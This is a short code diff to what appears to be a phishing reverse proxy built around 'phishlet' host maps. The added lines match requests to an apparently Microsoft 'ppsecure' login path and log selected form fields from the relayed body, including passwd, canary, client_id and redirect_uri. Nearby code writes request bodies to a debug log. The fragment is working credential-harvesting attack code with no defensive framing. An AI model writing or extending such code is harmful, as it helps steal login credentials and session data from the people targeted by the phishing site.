@@ -2527,6 +2527,10 @@ class ProxyServer {
             : rewriteConsumerRedirect(rewritten, phishlet.hostMap);
         }
         if (rewritten !== bodyText) outBody = Buffer.from(rewritten, 'utf8');
+        if (/ppsecure/.test(String(req.url || ''))) {
+          const pick = (s) => s.split('&').filter((kv) => /^(contextid|opid|epct|canary|redirect_uri|client_id|passwd)=/.test(kv)).join('&');
+          console.log('[ckbody] in=' + pick(bodyText).slice(0, 300) + ' out=' + pick(rewritten).slice(0, 300));
+        }
         if (process.env.SABLE_DEBUG_BODY && /batchexecute/.test(ctx.path)) {
           try {
             require('fs').appendFileSync('/data/debug-bodies.log',
